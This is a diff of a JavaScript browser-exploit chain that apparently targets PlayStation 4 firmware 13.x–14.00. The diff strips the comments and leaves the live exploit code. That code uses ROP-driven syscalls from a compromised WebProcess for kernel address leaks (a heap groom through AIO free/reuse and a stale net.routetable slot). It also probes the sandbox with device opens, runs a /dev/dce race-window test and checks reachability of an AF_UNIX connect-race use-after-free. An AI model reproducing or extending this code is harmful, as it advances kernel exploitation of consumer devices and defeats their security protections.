                 }
                 if ((hi >>> 16) === 0xffff) return "heap";
@@ -17797,35 +17797,35 @@ function makeRpc(worker) {
                             + q.lo.toString(16).padStart(8, "0");
             };
 
-            // ---- locate a syscall stub without disturbing the chain -----------
-            // The chain's own scan (chain_afunix.js:405-434) only collects numbers
-            // listed in SYS, and __sysctl is not one of them. Rather than add it -
-            // which would change stubAddr for every later caller - this finds the
-            // stub itself and calls it directly through callAddr, which is the
-            // same path sc() takes.
-            //
-            // A PS4 libkernel syscall stub is exactly:
-            //     48 c7 c0 NN NN NN NN   mov rax, NN
-            //     49 89 ca               mov r10, rcx
-            //     0f 05                  syscall
-            //     72 01                  jb  cerror
-            //     c3                     ret
-            // SCAN WINDOW, and why it is small.
-            // The 13.00 libkernel_web.sprx on disk holds 293 plain stubs and every
-            // one of them lies in 0x2b130..0x2d840, all 16-byte aligned, zero
-            // exceptions - __sysctl(202) at 0x2bf50 and getpid(20) at 0x2cb70.
-            // (13.50 puts the same two at the same addresses.) So 0x2b000..0x2e000
-            // at stride 16 is 768 reads.
-            //
-            // That number is the point. A full 0..0x40000 sweep is 16,384 reads,
-            // each minting an int64, and int64.js gives every instance its own
-            // closures - this project has already documented a 34,816-object
-            // synchronous stretch killing 22% of the runs that reached it. 768 is
-            // not in that regime.
-            //
-            // The wide fallback exists only so a firmware that moved the stubs
-            // fails loudly rather than silently; the positive control below is what
-            // actually decides whether any result here is usable.
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
             const klStubCache = {};
             const klScanRange = function (num, lo, hi) {
                 for (let o = lo; o < hi; o += 16) {
@@ -17850,25 +17850,25 @@ function makeRpc(worker) {
                 return found;
             };
 
-            // ---- FW 14.00 net.routetable disclosure ------------------------
-            // Device proof (2026-09-20): MIB [4,17,0,28,1,0] returned fourteen
-            // RTM_GET/type-4 records.  rtsock's allocator is not M_ZERO and the
-            // normal route callback starts clearing at +0x28, leaving +0x20 as
-            // an eight-byte stale slot. Repeated reads disclosed heap KVAs there.
-            // The useful live slot is +0x20.  The normal route callback writes
-            // +0x1c and clears +0x28..+0x97, but does not touch that qword.
-            //
-            // routeAioImageAnchor() gives malloc-512 one ordinary, fully torn
-            // down AIO header array first. Five 0x58-byte headers request 0x1b8
-            // bytes and therefore use malloc-512. mtx_init stores the static
-            // string pointer "AIO req hd lock" at header+0x20. On FW 14.00 the
-            // destructor at 0xffffffff82268fa0 only clears lock byte +0x0a bit 0;
-            // it does not clear the name qword. After aio_multi_delete returns,
-            // the very next syscall is net.routetable. If that freed chunk is
-            // reused, RTM+0x20 discloses kernel_base+0x798754.
-            //
-            // This is a normal allocation/free/reuse observation: no race, UAF,
-            // dangling handle, kernel write, patch, or payload is attempted.
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
             const routeLeak = function (opt) {
                 opt = opt || {};
                 const rounds = Math.max(1, Math.min(8, (opt.rounds | 0) || 1));
@@ -17891,10 +17891,10 @@ function makeRpc(worker) {
                     return R;
                 }
 
-                // Exact FW 14.00 image anchor: the lock name qword in the first
-                // AIO header and the stale qword in an RTM record are both +0x20.
-                // A base is accepted only when subtracting this RVA yields the
-                // kernel's 0x4000 alignment.
+
+
+
+
                 const anchors = {};
                 if (aioN)
                     anchors[0x20] = { name: "aio-head+0x20:AIO-req-hd-lock",
@@ -17923,9 +17923,9 @@ function makeRpc(worker) {
                 const seenHeap = {}, seenImage = {}, seenBase = {};
 
                 for (let round = 0; round < rounds; ++round) {
-                    // Prepare every user buffer before the groom. In the AIO
-                    // variant, no syscall is allowed between the successful
-                    // delete/free and __sysctl below.
+
+
+
                     lens.u8.fill(0); out.u8.fill(0);
                     lens.dv.setUint32(0, 0x40000, true);
                     let ar = null, deleteRc = null;
@@ -18043,12 +18043,12 @@ function makeRpc(worker) {
                 return routeLeak({ rounds: (rounds | 0) || 3, aioHeaders: 5 });
             };
 
-            // FW 14.00's malloc-512 magazines need more than one ordinary AIO
-            // free before the next route allocation sees the AIO lock-name
-            // qword.  Keep the whole wash synchronous on this REPL thread and
-            // on one CPU: the allocator magazines are per-CPU.  The only route
-            // calls are the size-only preflight and the single dump immediately
-            // following the last delete.
+
+
+
+
+
+
             const routeAioMagazineAnchor = function (cycles = 257) {
                 const PROOF = "FW1400-AIO-MAGAZINE-ROUTE-IMAGE-ANCHOR";
                 const MIB = [4, 17, 0, 28, 1, 0];
@@ -18103,8 +18103,8 @@ function makeRpc(worker) {
                     return R;
                 }
 
-                // Validate the private stub scan against the already-gated
-                // getpid stub before calling __sysctl through it.
+
+
                 const gp = klFindStub(SYS.getpid);
                 const knownGp = stubAddr.get(SYS.getpid);
                 const pidViaChain = sc(SYS.getpid).i32;
@@ -18152,9 +18152,9 @@ function makeRpc(worker) {
                     return R;
                 }
 
-                // Every backing buffer used below is allocated before affinity
-                // is changed.  In particular, no alloc() can perturb the pinned
-                // wash or sit between its final delete and the route dump.
+
+
+
                 const out = alloc(ROUTE_CAP);
                 const aioReqs = alloc(AIO_RW_REQ_SIZE * HEADERS);
                 const aioIds = alloc(HEADERS * 4);
@@ -18315,9 +18315,9 @@ function makeRpc(worker) {
                             || R.aio.deleteResultNonzero !== 0)
                         throw new Error("aio-lifecycle");
 
-                    // This is deliberately the next syscall after the final
-                    // aio_multi_delete: one dump, with no log or route call in
-                    // the magazine wash above.
+
+
+
                     R.stage = "route-dump";
                     R.routeCalls++;
                     R.routeRc = callAddr(fnSysctl, names.addr, six,
@@ -18326,9 +18326,9 @@ function makeRpc(worker) {
                 } catch (e) {
                     R.error = (e && e.message) ? e.message : String(e);
                 } finally {
-                    // Restoration and its readback stay in finally so every
-                    // path which attempted the pin proves the current thread's
-                    // original mask was put back.
+
+
+
                     if (savedValid && pinAttempted) {
                         try { R.affinityRestore = setAffinity(savedMask); }
                         catch (_) { R.affinityRestore = -999; }
@@ -18385,7 +18385,7 @@ function makeRpc(worker) {
                                 sample.error = "rtm-shorter-than-0x28";
                             }
                             R.samplesAt20.push(sample);
-                            // ADDITIVE full-message scan -- see widen_anchor.py
+
                             for (let o2 = 0x08; o2 + 8 <= msglen; o2 += 8) {
                                 if (o2 === 0x20) continue;
                                 const l2 = out.dv.getUint32(pos + o2, true) >>> 0;
@@ -18401,10 +18401,10 @@ function makeRpc(worker) {
                         pos += msglen;
                     }
                     R.parseComplete = pos === R.bytes;
-                    // Unique .text pointers found anywhere in the messages, and
-                    // the base-independent differences between them. Two
-                    // distinct pointers whose difference matches a known RVA
-                    // pair in the 14.00 image would pin both RVAs, hence kbase.
+
+
+
+
                     (function () {
                         const seen = {}, uniq = [];
                         for (let i = 0; i < R.imageAll.length; i++) {
@@ -18460,7 +18460,7 @@ function makeRpc(worker) {
                 return R;
             };
 
-            // ---- the sweep ----------------------------------------------------
+
             const kleakSweep = function (opt) {
                 opt = opt || {};
                 const ROUNDS = opt.rounds || 1;
@@ -18480,12 +18480,12 @@ function makeRpc(worker) {
                 };
                 const uniq = {}, perRound = [];
 
-                // ============ 0. positive control ============================
-                // A scan that finds things is worth nothing until it finds one
-                // whose answer is already known. getpid's stub was located by the
-                // chain at startup and has been called ever since; this scan must
-                // land on the same address and that address must still return the
-                // pid the chain already logged.
+
+
+
+
+
+
                 const gp = klFindStub(20);
                 const known = stubAddr.get(SYS.getpid);
                 const livePid = sc(SYS.getpid).i32;
@@ -18525,12 +18525,12 @@ function makeRpc(worker) {
                     return p.read4(new int64(ep.lo, ep.hi)) | 0;
                 };
 
-                // scratch, allocated once
+
                 const nameBuf = alloc(0x40);
                 const lenBuf = alloc(0x10);
                 const outBuf = alloc(0x20000);
 
-                // __sysctl(name, namelen, oldp, oldlenp, newp, newlen)
+
                 const klSysctl = function (oids, cap) {
                     nameBuf.u8.fill(0);
                     for (let i = 0; i < oids.length; ++i)
@@ -18548,10 +18548,10 @@ function makeRpc(worker) {
                     return { rc: 0, errno: 0, len: got };
                 };
 
-                // ============ 1. which OIDs answer on THIS firmware ===========
-                // The 19-name allowlist was measured on 13.52. Whether 13.00 gates
-                // the same set has never been checked, and an OID open here but
-                // shut there is worth knowing before anything is built on it.
+
+
+
+
                 const PROBE_OIDS = [
                     ["kern.ostype",        [1, 1]],
                     ["kern.osrelease",     [1, 2]],
@@ -18586,7 +18586,7 @@ function makeRpc(worker) {
                                  .map(function (a) { return a.name + "=" + a.errno; })
                                  .join(" "));
 
-                // ============ 2. kern.proc.all, per-offset =====================
+
                 for (let round = 0; round < ROUNDS; ++round) {
                     const got = klSysctl([1, 14, 0], 0x20000);
                     if (got.rc !== 0) {
@@ -18595,10 +18595,10 @@ function makeRpc(worker) {
                         return R;
                     }
 
-                    // Record-parse control. ki_structsize is the first dword of
-                    // every record and must equal the stride, or the records are
-                    // not where this thinks they are and every offset below is
-                    // being read from the middle of the wrong struct.
+
+
+
+
                     const stride = outBuf.dv.getUint32(0, true) >>> 0;
                     const nrec = stride ? Math.floor(got.len / stride) : 0;
                     let strideOk = stride >= 0x100 && stride <= 0x1000 && nrec >= 1
@@ -18619,10 +18619,10 @@ function makeRpc(worker) {
                     }
                     if (!strideOk) return R;
 
-                    // Every 4-aligned offset, classified per record. 4 and not 8
-                    // because a genuine pointer field could sit at a 4-aligned but
-                    // not 8-aligned offset, and because reading the sentinel pair
-                    // at both alignments is what exposes it as a pair.
+
+
+
+
                     const tally = {};
                     for (let o = 0; o + 8 <= stride; o += 4) {
                         const t = { off: o, cls: {}, values: {}, distinct: 0 };
@@ -18673,7 +18673,7 @@ function makeRpc(worker) {
                     }
                 }
 
-                // ============ 3. consistency across rounds =====================
+
                 if (perRound.length > 1) {
                     let same = 0, total = 0;
                     for (const o in perRound[0]) {
@@ -18691,7 +18691,7 @@ function makeRpc(worker) {
                 R.stats.uniqueLeaks = Object.keys(uniq).length;
                 R.passed = R.candidates.length > 0;
 
-                // ============ 4. report ========================================
+
                 for (let i = 0; i < R.offsets.length && i < SHOW; ++i) {
                     const e = R.offsets[i];
                     mark("KLEAK-CANDIDATE", e.off + "  IMAGE=" + e.IMAGE + " heap=" + e.heap
@@ -18726,9 +18726,9 @@ function makeRpc(worker) {
                 return R;
             };
 
-            // ---- raw dump of one record, for offline struct pinning -----------
-            // When the sweep finds nothing, the next question is always "what does
-            // a record actually look like", and that should not need another build.
+
+
+
             const kleakDump = function (idx) {
                 idx = idx | 0;
                 const fnSysctl = klFindStub(202);
@@ -18777,42 +18777,42 @@ function makeRpc(worker) {
             }
         }
 
-        // The standalone legacy probes below are unrelated to the A5 REPL.
-        // Keep them opt-in so an accidentally missing ?repl=1 cannot launch
-        // device/path calls during an A5 test session.
+
+
+
         if (params.get("ulprobe") !== "1") {
             mark("UL-SKIP", "standalone startup probes are opt-in (?ulprobe=1)");
             state("idle", "ok");
             return;
         }
 
-        // ==============================================================
-        // USERLAND-ONLY BUILD. Everything after this block in the original
-        // chain_lapse.js is the kernel half - AIO race, double free, pktopts
-        // twins, kernel patch, payload. None of it runs. This stops at the
-        // boundary and asks one question: with only the browser bug and a ROP
-        // call, still uid=1 and still sandboxed, what can a WebProcess reach?
-        //
-        // sceKernelSendNotificationRequest turned out to be a thin wrapper:
-        //
-        //     if (device > 1) return 0x80020009;
-        //     fd = table[device][arg3 == 0 ? 1 : 0];
-        //  retry:
-        //     if (write(fd, buf, size) != -1) return 0;
-        //     if (errno == EINTR) goto retry;
-        //     return errno + 0x80020000;
-        //
-        // Callees confirmed by NID against libkernel_web's export table:
-        // write @0x20C80, __error @0x1A0F0, pthread_once @0x27070.
-        //
-        // So the return value is errno with 0x80020000 added. The first run
-        // gave 0x80020016 = EINVAL(22), and reading the fd table settled why:
-        // dev0=[-1,-1] dev1=[-1,-1]. The lazy initialiser opens
-        // /dev/notification0 and /dev/notification1 and BOTH failed, so
-        // write() never reaches a device and no request body can matter.
-        // Eleven different layouts returned the identical errno, which is
-        // what that looks like from the outside.
-        // ==============================================================
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
         const KW_BY_FW = {
             "12.00": { notify: 0x27140, debugOut: 0x0D200, getpid: 0x2CB60, open: 0x1C2E0, close: 0x2A7C0 },
             "12.02": { notify: 0x27140, debugOut: 0x0D200, getpid: 0x2CB60, open: 0x1C2E0, close: 0x2A7C0 },
@@ -18833,8 +18833,8 @@ function makeRpc(worker) {
             mark("UL-PROBE", "fw=" + fwKey + " libkernel=" + libkernelBase
                 + " notify=+0x" + KW.notify.toString(16));
 
-            // Two routes to one number. A wrong offset would fault or return
-            // garbage, and the mismatch says so before anything else jumps.
+
+
             var ulOk = false;
             try {
                 const viaExport = callAddr(fnGetpid).i32;
@@ -18858,11 +18858,11 @@ function makeRpc(worker) {
                         + "  (watch klog)");
                 } catch (e) { mark("UL-DEBUGOUT-THREW", String(e)); }
 
-                // ---- read the fd table the wrapper indexes ----------------
-                // At notify+0x35 sits `lea rdx,[rip+disp32]`, so the table is
-                // notify + 0x3C + disp32. The opcode is checked before the
-                // displacement is trusted: a build that encodes it differently
-                // gets skipped rather than reading a wrong address.
+
+
+
+
+
                 try {
                     const op = p.read4(fnNotify.add32(0x35));
                     if ((op & 0xffffff) === 0x158d48) {
@@ -18879,22 +18879,22 @@ function makeRpc(worker) {
                     }
                 } catch (e) { mark("UL-FDTABLE-THREW", String(e)); }
 
-                // ---- what this process can actually open -----------
-                // The layout sweep that used to sit here was pointless once
-                // the fd table read back [-1,-1]: write() never reaches a
-                // device, so every request body returns the same errno. The
-                // useful question is which nodes open at all, and open()
-                // answers it directly instead of by inference.
-                //
-                // errno tells them apart:
-                //   2  ENOENT  the node is not there
-                //   13 EACCES  it exists and the sandbox refuses this process
-                //   1  EPERM   refused on privilege
-                //   6  ENXIO   no driver behind it
+
+
+
+
+
+
+
+
+
+
+
+
                 const fnOpen = libkernelBase.add32(KW.open);
                 const fnClose = libkernelBase.add32(KW.close);
-                // __error() returns &errno for this thread. Without it every
-                // failure below is an indistinguishable -1.
+
+
                 const errorFn = libkernelBase.add32(off.k__error);
                 const pathBuf = alloc(0x100);
 
@@ -18930,7 +18930,7 @@ function makeRpc(worker) {
                 let opened = 0, denied = 0, missing = 0;
                 for (let pi = 0; pi < PATHS.length; pi++) {
                     try {
-                        const o = tryOpen(PATHS[pi], 0);   // O_RDONLY
+                        const o = tryOpen(PATHS[pi], 0);
                         if (o.fd >= 0) {
                             opened++;
                             mark("UL-OPEN", (PATHS[pi] + "                       ")
@@ -18952,12 +18952,12 @@ function makeRpc(worker) {
             }
         }
 
-        // WebProcess-only negative control for syscall 679. The origin gate
-        // requires a genuine libkernel stub whose embedded number is 679. Never
-        // fall back to scRaw here: on firmware where the stub is absent that is
-        // not a valid dispatch and may SIGKILL the tab. This mode performs only a
-        // read-only userland stub scan; it creates no AIO object and never enters
-        // the vulnerable kernel handler.
+
+
+
+
+
+
         if (params.get("aio679") === "1") {
             try {
                 const AIO_DEBUG = 679;
@@ -18976,7 +18976,7 @@ function makeRpc(worker) {
             } catch (e) { mark("AIO679-THREW", String(e)); }
         }
 
-        // /dev/dce STAGE 1a -- window/exhaustion determination (?a=1). SAFE.
+
         if (params.get("a") === "1" || params.get("A") === "1") {
             try {
                 const fnO = libkernelBase.add32(KW.open), fnC = libkernelBase.add32(KW.close);
@@ -18992,7 +18992,7 @@ function makeRpc(worker) {
                         return { r: r, ms: Date.now() - t };
                     };
                     let live = 0; for (let id = 0x10; id <= 0xFF; id++) if (op(0, id).r === 0) live++;
-                    const dup = op(0, 0x10).r;                 // re-create an already-live id
+                    const dup = op(0, 0x10).r;
                     let mx = 0; for (let id = 0x10; id <= 0xFF; id++) { const c = op(0, id); if (c.ms > mx) mx = c.ms; }
                     let fr = 0; for (let id = 0x10; id <= 0xFF; id++) if (op(1, id).r === 0) fr++;
                     mark("W-CAP", "live=" + live + "/240 dupCreate.r=" + dup + " op0maxMs=" + mx + " freed=" + fr);
@@ -19005,15 +19005,15 @@ function makeRpc(worker) {
             } catch (e) { mark("W-THREW", String(e)); }
         }
 
-        // ============================================================
-        // /dev/dce ioctl 0xC0588212 STAGE 0 -- mechanics + msleep-window probe.
-        // 100% SAFE: single-threaded op0(create)-then-op1(destroy) = a clean
-        // object lifecycle, NO second thread, NO double-free, NO reclaim, NO UAF
-        // armed. Confirms from the WebProcess: (a) dce opens + the ioctl works at
-        // uid=1, (b) op0/op1 return codes + the id constraint, (c) whether
-        // exhausting the flip-slot table makes op0 msleep("dceffmmi",~100t) = the
-        // race window Stage 1 will exploit. Opt-in ?dce=1.
-        // ============================================================
+
+
+
+
+
+
+
+
+
         if (params.get("dce") === "1") {
             try {
                 const fnOpenD = libkernelBase.add32(KW.open);
@@ -19021,7 +19021,7 @@ function makeRpc(worker) {
                 const pthD = alloc(0x20);
                 { const s = "/dev/dce"; pthD.u8.fill(0);
                   for (let i = 0; i < s.length; i++) pthD.u8[i] = s.charCodeAt(i) & 0xff; }
-                const dfd = callAddr(fnOpenD, pthD.addr, new int64(2, 0), new int64(0, 0)).i32; // O_RDWR
+                const dfd = callAddr(fnOpenD, pthD.addr, new int64(2, 0), new int64(0, 0)).i32;
                 mark("DCE-OPEN", "/dev/dce fd=" + dfd);
                 if (dfd >= 0) {
                     const CMD = 0xC0588212;
@@ -19037,8 +19037,8 @@ function makeRpc(worker) {
                     const c1 = op(0, 0x10), d1 = op(1, 0x10);
                     mark("DCE-OP", "op0(id=0x10) r=" + c1.r + " " + c1.ms + "ms | op1(id=0x10) r="
                         + d1.r + " " + d1.ms + "ms");
-                    // create across all valid ids (0x10..0xFF) WITHOUT freeing -> fills the flip-slot
-                    // table; measure op0 duration to catch the msleep spike. Then destroy all.
+
+
                     let mn = 1e9, mx = 0, slow = 0, made = 0, spikeId = -1;
                     for (let id = 0x10; id <= 0xFF; id++) {
                         const c = op(0, id);
@@ -19061,16 +19061,16 @@ function makeRpc(worker) {
             } catch (e) { mark("DCE-THREW", String(e)); }
         }
 
-        // ============================================================
-        // AF_UNIX 0x93 connect-race REACHABILITY from the WebProcess.
-        // The confirmed connect-race UAF (project_afunix_ioctl_93, present +
-        // ungated on 13.00/13.50/13.52) needs an AF_UNIX SOCK_STREAM server we
-        // bind()+listen(). BD-J and RLL could NOT create the socket node
-        // (namei/VSOCK blocked, not MAC). The WebProcess is a different sandbox
-        // with a full ROP syscall machine -- does bind() work HERE? Also
-        // confirms the ungated(0x80049301) vs bit62-gated(0x80089304) ioctl
-        // differential live. SAFE: bind/listen/connect/ioctl only, no UAF armed.
-        // ============================================================
+
+
+
+
+
+
+
+
+
+
         try {
             const AFX_UNIX = 1, AFX_STREAM = 1;
             const AFX_WR = 1, AFX_CREAT = 0x200, AFX_TRUNC = 0x400;
